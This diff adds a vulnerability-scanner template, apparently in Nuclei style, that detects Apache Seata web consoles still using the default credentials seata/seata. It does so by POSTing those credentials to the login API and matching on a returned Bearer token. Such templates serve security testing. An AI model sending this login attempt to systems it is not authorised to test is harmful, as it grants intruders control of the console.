@@ -1,0 +1,55 @@
+id: apache-seata-default-login
+name: Apache Seata - Default Login
+author: s4e-io
+severity: high
+description: Apache Seata Server 1.5.0 through 2.3.x ships a web console with the default credentials seata/seata. An attacker can log in to the console and view or manage global transactions, branch sessions and global locks.
+tags:
+- seata
+- apache
+- default-login
+- vuln
+- nuclei
+references:
+- https://github.com/apache/incubator-seata/blob/v2.3.0/server/src/main/resources/application.yml
+- https://github.com/apache/incubator-seata/pull/7261
+info:
+  cwe-id: CWE-522
+  cvss-score: 8.3
+  cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:C/C:L/I:L/A:L
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+requests:
+- method: GET
+  path:
+  - /
+  redirects: true
+  max-redirects: 2
+- raw:
+  - 'POST /api/v1/auth/login HTTP/1.1
+
+    Host: {{Host}}
+
+    Content-Type: application/json
+
+
+    {"username":"{{username}}","password":"{{password}}"}'
+  attack: pitchfork
+  payloads:
+    username:
+    - seata
+    password:
+    - seata
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: dsl
+    condition: and
+    dsl:
+    - status_code == 200
+    - contains(content_type, "application/json")
+    - contains_all(body, "\"data\":\"Bearer","\"success\":true")
+    - regex("(?mi)^authorization:\\s*Bearer\\s+ey", header)
+  - type: dsl
+    condition: and
+    dsl:
+    - ((status_code_1 == 200) && contains(body_1, "<title>Seata</title>"))
